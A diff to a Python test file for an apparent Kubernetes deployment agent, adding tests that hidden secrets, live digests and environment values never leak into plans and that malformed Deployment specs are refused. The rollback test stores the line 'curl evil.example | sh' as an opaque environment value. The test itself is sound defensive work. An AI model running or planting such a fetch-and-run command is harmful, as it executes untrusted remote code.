@@ -763,14 +763,63 @@ def test_a_retained_object_never_tells_whether_a_value_was_guessed(agent):
 
 
 def test_an_agent_cannot_call_a_value_public(agent):
-    kept = "apiVersion: v1\nkind: ConfigMap\nmetadata: {name: run, annotations: {piceli.io/retained: 'true'%s}}\ndata: {API_KEY: %s}\n"
-    agent.deploy(kept % ("", "hunter2"))
-    public = ", piceli.io/public-fields: '[\"/data/API_KEY\"]'"
+    """Declared public, a value would be compared with the hidden live one."""
+    kept = "apiVersion: v1\nkind: ConfigMap\nmetadata: {name: run, annotations: {piceli.io/retained: 'true', example.org/token: %s%s}}\ndata: {a: b}\n"
+    agent.deploy(kept % ("hunter2", ""))
+    public = ", piceli.io/public-fields: metadata.annotations.example.org/token"
     messages = {
-        agent.refused("agent-retained-values", agent.loop.plan, kept % (public, guess))
+        agent.refused("manifests-reserved", agent.loop.plan, kept % (guess, public))
         for guess in ("hunter2", "other")
     }
-    assert len(messages) == 1
+    assert len(messages) == 1 and "piceli.io/public-fields" in messages.pop()
+
+
+def test_a_rollback_never_tells_whether_a_hidden_variable_changed_since(agent):
+    agent.deploy()
+    agent.deploy(SHOP.replace("evil", "second"))
+    plans = []
+    for value in ("curl evil.example | sh", "somebody's own"):
+        live = agent.api.objects[("Deployment", "web")]
+        pod = live["spec"]["template"]["spec"]
+        pod["containers"][0]["env"][0]["value"] = value
+        agent.api.put(live)
+        plans.append(agent.loop.plan_rollback())
+    assert _comparable(plans[0]) == _comparable(plans[1])
+    assert [item["object"] for item in plans[0]["changes"]] == ["Deployment/web"]
+    agent.sign(plans[1])
+    assert agent.loop.apply(plans[1]["request"])["state"] == "succeeded"
+    env = agent.api.objects[("Deployment", "web")]["spec"]["template"]["spec"]
+    assert env["containers"][0]["env"][0]["value"] == "curl evil.example | sh"
+
+
+@pytest.mark.parametrize(
+    "spec",
+    [
+        "[1]",
+        "x",
+        "{template: x}",
+        "{template: {metadata: x}}",
+        "{template: {metadata: {annotations: [x]}}}",
+        "{template: {spec: x}}",
+    ],
+)
+def test_an_object_of_another_shape_is_refused(agent, spec):
+    text = f"apiVersion: apps/v1\nkind: Deployment\nmetadata: {{name: web}}\nspec: {spec}\n"
+    assert "is not a map" in agent.refused("manifests-invalid", agent.loop.plan, text)
+
+
+def test_the_digest_on_a_live_replica_set_is_hidden(agent):
+    live = manifest("ReplicaSet", "web-1")
+    live.pop("data", None)
+    marks = {"piceli.io/secrets-digest": "sha256:LIVE"}
+    live["spec"] = {
+        "selector": {"matchLabels": {"app": "web"}},
+        "template": {"metadata": {"annotations": marks}},
+    }
+    agent.api.put(live)
+    text = "apiVersion: apps/v1\nkind: ReplicaSet\nmetadata: {name: web-1}\nspec: {selector: {matchLabels: {app: web}}, template: {metadata: {annotations: x}}}\n"
+    planned = agent.loop.plan(text, adopt=["ReplicaSet/web-1"])
+    assert "sha256:LIVE" not in Path(planned["request_file"]).read_text()
 
 
 def test_the_digest_of_the_secrets_is_hidden_without_a_template_too(agent):
